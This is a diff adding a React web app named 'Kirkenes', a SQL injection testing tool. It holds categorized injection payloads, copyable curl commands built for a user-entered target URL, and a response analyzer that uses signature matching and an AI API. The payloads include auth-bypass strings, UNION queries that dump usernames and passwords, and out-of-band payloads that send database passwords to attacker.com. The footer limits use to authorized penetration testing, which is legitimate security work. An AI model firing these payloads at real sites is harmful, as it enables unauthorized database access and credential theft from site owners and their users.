@@ -1,0 +1,401 @@
+import { useState } from "react";
+
+const PAYLOADS = {
+  "Error-Based": [
+    "'",
+    "''",
+    "`",
+    "\"",
+    "' OR '1'='1",
+    "' OR 1=1--",
+    "' OR 1=1#",
+    "' OR 1=1/*",
+    "admin'--",
+    "' UNION SELECT NULL--",
+    "' AND 1=CONVERT(int,(SELECT TOP 1 table_name FROM information_schema.tables))--",
+    "' AND extractvalue(1,concat(0x7e,(SELECT version())))--",
+    "1' AND (SELECT * FROM (SELECT(SLEEP(0)))a)--",
+    "' OR 1 GROUP BY CONCAT(version(),floor(rand(0)*2)) HAVING MIN(0)--",
+  ],
+  "Boolean-Based": [
+    "' AND '1'='1",
+    "' AND '1'='2",
+    "1 AND 1=1",
+    "1 AND 1=2",
+    "' AND 1=1--",
+    "' AND 1=2--",
+    "1' AND '1'='1'--",
+    "1' AND '1'='2'--",
+    "' OR 'x'='x",
+    "' OR 'x'='y",
+    "1 OR 1=1",
+    "1 OR 1=2",
+  ],
+  "Time-Based": [
+    "'; WAITFOR DELAY '0:0:5'--",
+    "'; WAITFOR DELAY '0:0:0'--",
+    "' AND SLEEP(5)--",
+    "' AND SLEEP(0)--",
+    "1; SELECT SLEEP(5)",
+    "1; SELECT SLEEP(0)",
+    "'; SELECT pg_sleep(5)--",
+    "'; SELECT pg_sleep(0)--",
+    "' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--",
+  ],
+  "UNION-Based": [
+    "' UNION SELECT NULL--",
+    "' UNION SELECT NULL,NULL--",
+    "' UNION SELECT NULL,NULL,NULL--",
+    "' UNION ALL SELECT NULL--",
+    "' UNION SELECT 1,2,3--",
+    "' UNION SELECT table_name,NULL FROM information_schema.tables--",
+    "' UNION SELECT column_name,NULL FROM information_schema.columns WHERE table_name='users'--",
+    "' UNION SELECT username,password FROM users--",
+    "1 UNION SELECT 1,group_concat(table_name) FROM information_schema.tables WHERE table_schema=database()--",
+  ],
+  "Auth Bypass": [
+    "' OR 1=1--",
+    "' OR 'a'='a",
+    "') OR ('1'='1",
+    "admin'--",
+    "admin' #",
+    "admin'/*",
+    "' OR 1=1#",
+    "') OR 1=1--",
+    "' OR ''='",
+    "1' OR '1'='1",
+  ],
+  "Out-of-Band": [
+    "' AND LOAD_FILE(CONCAT('\\\\\\\\',(SELECT password FROM mysql.user LIMIT 1),'.attacker.com\\\\foo'))--",
+    "'; EXEC master..xp_dirtree '//attacker.com/a'--",
+    "' UNION SELECT UTL_HTTP.REQUEST('http://attacker.com/'||(SELECT user FROM dual)) FROM dual--",
+  ],
+};
+
+const ERROR_SIGNATURES = [
+  "you have an error in your sql syntax",
+  "warning: mysql",
+  "unclosed quotation mark",
+  "quoted string not properly terminated",
+  "ora-00933","ora-00907","ora-01756",
+  "microsoft ole db provider for sql server",
+  "odbc sql server driver",
+  "syntax error converting",
+  "invalid column name",
+  "sqlexception",
+  "pg_query",
+  "supplied argument is not a valid mysql",
+  "column count doesn't match",
+  "unterminated string constant",
+  "sqlite_error",
+];
+
+const DB_FINGERPRINTS = {
+  MySQL: ["you have an error in your sql syntax","mysql_fetch","supplied argument is not a valid mysql","warning: mysql"],
+  MSSQL: ["microsoft ole db","odbc sql server","unclosed quotation mark","sqlserver","mssql"],
+  Oracle: ["ora-","oracle","ociexecute"],
+  PostgreSQL: ["pg_query","pg_exec","postgresql","unterminated quoted identifier"],
+  SQLite: ["sqlite_error","sqlite3","sqliteexception"],
+};
+
+function CopyBtn({ text, label = "Copy" }) {
+  const [copied, setCopied] = useState(false);
+  return (
+    <button
+      onClick={() => { navigator.clipboard.writeText(text); setCopied(true); setTimeout(() => setCopied(false), 1500); }}
+      style={{
+        background: "none", border: "1px solid #2a2a2a", color: copied ? "#fff" : "#666",
+        padding: "4px 12px", borderRadius: "20px", fontSize: "11px", cursor: "pointer",
+        fontFamily: "inherit", transition: "all 0.2s", whiteSpace: "nowrap",
+      }}
+    >
+      {copied ? "Copied" : label}
+    </button>
+  );
+}
+
+export default function Kirkenes() {
+  const [url, setUrl] = useState("");
+  const [param, setParam] = useState("");
+  const [method, setMethod] = useState("GET");
+  const [activeCategory, setActiveCategory] = useState("Error-Based");
+  const [response, setResponse] = useState("");
+  const [analyzing, setAnalyzing] = useState(false);
+  const [analysis, setAnalysis] = useState(null);
+  const [tab, setTab] = useState("payloads");
+
+  const buildCurl = (payload) => {
+    const encoded = encodeURIComponent(payload);
+    if (method === "GET") {
+      const base = url.includes("?") ? url : `${url}?`;
+      return `curl -s "${base}${param}=${encoded}"`;
+    }
+    return `curl -s -X POST "${url}" -d "${param}=${encoded}"`;
+  };
+
+  const analyzeResponse = async () => {
+    if (!response.trim()) return;
+    setAnalyzing(true);
+    setAnalysis(null);
+    try {
+      const res = await fetch("https://api.anthropic.com/v1/messages", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          model: "claude-sonnet-4-20250514",
+          max_tokens: 1000,
+          system: `You are a SQL injection detection expert. Analyze the provided HTTP response and return ONLY a JSON object (no markdown, no preamble) with these fields:
+{"verdict":"VULNERABLE"|"LIKELY_VULNERABLE"|"LIKELY_SAFE"|"SAFE","confidence":0-100,"db_type":"MySQL"|"MSSQL"|"Oracle"|"PostgreSQL"|"SQLite"|"Unknown","indicators":["string",...],"recommendation":"string","injection_type":"Error-Based"|"Boolean-Based"|"Time-Based"|"UNION-Based"|"None"|"Unknown"}`,
+          messages: [{ role: "user", content: `Analyze this HTTP response for SQL injection evidence:\n\n${response}` }],
+        }),
+      });
+      const data = await res.json();
+      const text = data.content?.find(b => b.type === "text")?.text || "{}";
+      setAnalysis(JSON.parse(text.replace(/```json|```/g, "").trim()));
+    } catch {
+      setAnalysis({ verdict: "ERROR", confidence: 0, indicators: ["Analysis failed — check API connectivity"], recommendation: "", injection_type: "Unknown", db_type: "Unknown" });
+    }
+    setAnalyzing(false);
+  };
+
+  const quickScan = () => {
+    const lower = response.toLowerCase();
+    const found = ERROR_SIGNATURES.filter(sig => lower.includes(sig));
+    const db = Object.entries(DB_FINGERPRINTS).find(([, sigs]) => sigs.some(s => lower.includes(s)))?.[0] || "Unknown";
+    setAnalysis({
+      verdict: found.length > 0 ? "VULNERABLE" : "LIKELY_SAFE",
+      confidence: found.length > 0 ? 85 : 30,
+      db_type: db,
+      indicators: found.length > 0 ? found.map(s => `Matched: "${s}"`) : ["No common SQL error signatures detected"],
+      recommendation: found.length > 0 ? "Error-based SQLi likely present. Test UNION and boolean payloads." : "No obvious errors. Try time-based or boolean payloads.",
+      injection_type: found.length > 0 ? "Error-Based" : "None",
+    });
+  };
+
+  const verdictStyles = {
+    VULNERABLE:        { color: "#ff4444", bg: "#1a0000" },
+    LIKELY_VULNERABLE: { color: "#ff9900", bg: "#1a0e00" },
+    LIKELY_SAFE:       { color: "#aaa",    bg: "#111" },
+    SAFE:              { color: "#fff",    bg: "#111" },
+    ERROR:             { color: "#555",    bg: "#111" },
+  };
+
+  return (
+    <div style={{ background: "#000", minHeight: "100vh", color: "#fff", fontFamily: "-apple-system, BlinkMacSystemFont, 'SF Pro Display', 'Helvetica Neue', sans-serif", padding: "0" }}>
+      <style>{`
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        ::-webkit-scrollbar { width: 4px; }
+        ::-webkit-scrollbar-track { background: transparent; }
+        ::-webkit-scrollbar-thumb { background: #2a2a2a; border-radius: 2px; }
+        input, textarea, select {
+          background: transparent;
+          border: none;
+          color: #fff;
+          font-family: inherit;
+          outline: none;
+          font-size: 14px;
+        }
+        ::placeholder { color: #444; }
+        button { font-family: inherit; cursor: pointer; }
+      `}</style>
+
+      {/* Header */}
+      <div style={{ display: "flex", justifyContent: "space-between", alignItems: "center", padding: "28px 36px 0" }}>
+        <span style={{ fontSize: "20px", fontWeight: "700", letterSpacing: "-0.02em" }}>Kirkenes</span>
+        <span style={{ fontSize: "16px", fontWeight: "600", letterSpacing: "-0.01em" }}>Ver 1.0.1</span>
+      </div>
+
+      <div style={{ padding: "36px 36px 0" }}>
+
+        {/* Target Configuration */}
+        <div style={{ fontSize: "10px", fontWeight: "700", letterSpacing: "0.12em", color: "#fff", marginBottom: "10px", textTransform: "uppercase" }}>
+          Target Configuration
+        </div>
+
+        <div style={{ background: "#141414", borderRadius: "32px", padding: "16px 24px", marginBottom: "16px", display: "grid", gridTemplateColumns: "1fr 160px 80px", gap: "12px", alignItems: "center" }}>
+          <input value={url} onChange={e => setUrl(e.target.value)} placeholder="https://target.com/page.php" style={{ fontSize: "14px" }} />
+          <input value={param} onChange={e => setParam(e.target.value)} placeholder="parameter" style={{ borderLeft: "1px solid #222", paddingLeft: "14px", fontSize: "14px" }} />
+          <select value={method} onChange={e => setMethod(e.target.value)} style={{ borderLeft: "1px solid #222", paddingLeft: "14px", fontSize: "14px", appearance: "none", background: "transparent", color: "#fff" }}>
+            <option value="GET" style={{ background: "#141414" }}>GET</option>
+            <option value="POST" style={{ background: "#141414" }}>POST</option>
+          </select>
+        </div>
+
+        {/* Main Panel */}
+        <div style={{ background: "#141414", borderRadius: "32px", padding: "28px", minHeight: "500px" }}>
+
+          {/* Tabs */}
+          <div style={{ display: "flex", gap: "4px", marginBottom: "24px", background: "#0a0a0a", borderRadius: "20px", padding: "4px", width: "fit-content" }}>
+            {["payloads", "analyzer"].map(t => (
+              <button key={t} onClick={() => setTab(t)} style={{
+                background: tab === t ? "#222" : "transparent",
+                border: "none", color: tab === t ? "#fff" : "#555",
+                padding: "7px 20px", borderRadius: "16px", fontSize: "12px",
+                fontWeight: tab === t ? "600" : "400", letterSpacing: "0.03em",
+                textTransform: "capitalize", transition: "all 0.2s",
+              }}>
+                {t.charAt(0).toUpperCase() + t.slice(1)}
+              </button>
+            ))}
+          </div>
+
+          {tab === "payloads" && (
+            <>
+              {/* Category Pills */}
+              <div style={{ display: "flex", gap: "6px", flexWrap: "wrap", marginBottom: "20px" }}>
+                {Object.keys(PAYLOADS).map(cat => (
+                  <button key={cat} onClick={() => setActiveCategory(cat)} style={{
+                    background: activeCategory === cat ? "#fff" : "#1e1e1e",
+                    border: "none",
+                    color: activeCategory === cat ? "#000" : "#777",
+                    padding: "6px 14px", borderRadius: "20px", fontSize: "12px",
+                    fontWeight: activeCategory === cat ? "600" : "400",
+                    transition: "all 0.2s",
+                  }}>
+                    {cat} <span style={{ opacity: 0.5, fontSize: "10px" }}>{PAYLOADS[cat].length}</span>
+                  </button>
+                ))}
+              </div>
+
+              {/* Payload List */}
+              <div style={{ background: "#0d0d0d", borderRadius: "20px", overflow: "hidden" }}>
+                <div style={{ display: "grid", gridTemplateColumns: "1fr auto", padding: "10px 20px", borderBottom: "1px solid #1a1a1a" }}>
+                  <span style={{ fontSize: "10px", fontWeight: "700", letterSpacing: "0.1em", color: "#444", textTransform: "uppercase" }}>Payload</span>
+                  <span style={{ fontSize: "10px", fontWeight: "700", letterSpacing: "0.1em", color: "#444", textTransform: "uppercase" }}>Command</span>
+                </div>
+                {PAYLOADS[activeCategory].map((payload, i) => {
+                  const cmd = buildCurl(payload);
+                  return (
+                    <div key={i} style={{ display: "grid", gridTemplateColumns: "1fr auto", padding: "12px 20px", borderBottom: "1px solid #141414", alignItems: "center", gap: "16px", transition: "background 0.15s" }}
+                      onMouseEnter={e => e.currentTarget.style.background = "#111"}
+                      onMouseLeave={e => e.currentTarget.style.background = "transparent"}>
+                      <code style={{ color: "#e0e0e0", fontSize: "12px", fontFamily: "'SF Mono', 'Fira Code', monospace", wordBreak: "break-all" }}>
+                        {payload}
+                      </code>
+                      <div style={{ display: "flex", alignItems: "center", gap: "8px" }}>
+                        <code style={{ color: "#555", fontSize: "11px", fontFamily: "'SF Mono', 'Fira Code', monospace", maxWidth: "260px", overflow: "hidden", textOverflow: "ellipsis", whiteSpace: "nowrap" }}>
+                          {url ? cmd : "—"}
+                        </code>
+                        {url && <CopyBtn text={cmd} />}
+                      </div>
+                    </div>
+                  );
+                })}
+              </div>
+
+              <div style={{ display: "flex", justifyContent: "space-between", alignItems: "center", marginTop: "14px", padding: "0 4px" }}>
+                <span style={{ fontSize: "11px", color: "#444" }}>
+                  {Object.values(PAYLOADS).flat().length} payloads · {Object.keys(PAYLOADS).length} categories
+                </span>
+                {url && <CopyBtn text={PAYLOADS[activeCategory].map(p => buildCurl(p)).join("\n")} label={`Copy all ${activeCategory}`} />}
+              </div>
+            </>
+          )}
+
+          {tab === "analyzer" && (
+            <div style={{ display: "grid", gridTemplateColumns: "1fr 1fr", gap: "16px" }}>
+              {/* Left */}
+              <div>
+                <div style={{ fontSize: "10px", fontWeight: "700", letterSpacing: "0.12em", color: "#444", textTransform: "uppercase", marginBottom: "10px" }}>
+                  Paste HTTP Response
+                </div>
+                <div style={{ background: "#0d0d0d", borderRadius: "20px", padding: "16px", marginBottom: "12px" }}>
+                  <textarea
+                    value={response}
+                    onChange={e => setResponse(e.target.value)}
+                    placeholder={"HTTP/1.1 200 OK\n\n<html>...\nYou have an error in your SQL syntax...\n"}
+                    style={{ width: "100%", height: "220px", resize: "vertical", fontSize: "12px", lineHeight: "1.6", fontFamily: "'SF Mono', 'Fira Code', monospace", color: "#ccc" }}
+                  />
+                </div>
+                <div style={{ display: "flex", gap: "8px" }}>
+                  <button onClick={analyzeResponse} disabled={analyzing || !response.trim()} style={{
+                    background: !response.trim() || analyzing ? "#1a1a1a" : "#fff",
+                    border: "none", color: !response.trim() || analyzing ? "#444" : "#000",
+                    padding: "10px 20px", borderRadius: "20px", fontSize: "12px",
+                    fontWeight: "600", transition: "all 0.2s",
+                  }}>
+                    {analyzing ? "Analyzing..." : "AI Analyze"}
+                  </button>
+                  <button onClick={quickScan} disabled={!response.trim()} style={{
+                    background: "none", border: "1px solid #2a2a2a",
+                    color: !response.trim() ? "#333" : "#888",
+                    padding: "10px 20px", borderRadius: "20px", fontSize: "12px",
+                    fontWeight: "500", transition: "all 0.2s",
+                  }}>
+                    Quick Scan
+                  </button>
+                </div>
+                <p style={{ fontSize: "10px", color: "#333", marginTop: "10px", lineHeight: "1.5" }}>
+                  AI Analyze uses Claude for deep detection. Quick Scan uses local signature matching.
+                </p>
+              </div>
+
+              {/* Right */}
+              <div>
+                <div style={{ fontSize: "10px", fontWeight: "700", letterSpacing: "0.12em", color: "#444", textTransform: "uppercase", marginBottom: "10px" }}>
+                  Results
+                </div>
+                {!analysis ? (
+                  <div style={{ background: "#0d0d0d", borderRadius: "20px", height: "260px", display: "flex", alignItems: "center", justifyContent: "center", color: "#2a2a2a", fontSize: "13px" }}>
+                    Awaiting input
+                  </div>
+                ) : (
+                  <div style={{ background: "#0d0d0d", borderRadius: "20px", padding: "20px" }}>
+                    {/* Verdict */}
+                    <div style={{
+                      display: "inline-block", padding: "6px 16px", borderRadius: "20px",
+                      background: (verdictStyles[analysis.verdict] || verdictStyles.ERROR).bg,
+                      color: (verdictStyles[analysis.verdict] || verdictStyles.ERROR).color,
+                      fontSize: "13px", fontWeight: "700", letterSpacing: "0.05em", marginBottom: "16px",
+                      border: `1px solid ${(verdictStyles[analysis.verdict] || verdictStyles.ERROR).color}22`,
+                    }}>
+                      {analysis.verdict}
+                    </div>
+                    <div style={{ fontSize: "11px", color: "#444", marginBottom: "16px" }}>
+                      Confidence: <span style={{ color: "#888" }}>{analysis.confidence}%</span>
+                    </div>
+
+                    <div style={{ display: "grid", gridTemplateColumns: "1fr 1fr", gap: "8px", marginBottom: "16px" }}>
+                      {[["Database", analysis.db_type], ["Type", analysis.injection_type]].map(([label, val]) => (
+                        <div key={label} style={{ background: "#111", borderRadius: "12px", padding: "10px 14px" }}>
+                          <div style={{ fontSize: "9px", fontWeight: "700", letterSpacing: "0.1em", color: "#444", textTransform: "uppercase", marginBottom: "4px" }}>{label}</div>
+                          <div style={{ fontSize: "13px", color: "#ccc" }}>{val}</div>
+                        </div>
+                      ))}
+                    </div>
+
+                    <div style={{ marginBottom: "12px" }}>
+                      <div style={{ fontSize: "9px", fontWeight: "700", letterSpacing: "0.1em", color: "#444", textTransform: "uppercase", marginBottom: "8px" }}>Indicators</div>
+                      {(analysis.indicators || []).map((ind, i) => (
+                        <div key={i} style={{ fontSize: "11px", color: "#888", padding: "4px 0", borderBottom: "1px solid #161616" }}>
+                          {ind}
+                        </div>
+                      ))}
+                    </div>
+
+                    {analysis.recommendation && (
+                      <div style={{ background: "#111", borderRadius: "12px", padding: "12px 14px", fontSize: "11px", color: "#666", lineHeight: "1.6" }}>
+                        {analysis.recommendation}
+                      </div>
+                    )}
+                  </div>
+                )}
+              </div>
+            </div>
+          )}
+        </div>
+
+        {/* Footer */}
+        <div style={{ display: "flex", justifyContent: "space-between", alignItems: "center", padding: "20px 4px 32px" }}>
+          <span style={{ fontSize: "10px", color: "#333", letterSpacing: "0.05em" }}>
+            For authorized penetration testing &amp; bug bounty use only
+          </span>
+          <span style={{ fontSize: "10px", color: "#333", letterSpacing: "0.05em" }}>
+            Created by Jiwon Park 2026
+          </span>
+        </div>
+
+      </div>
+    </div>
+  );
+}
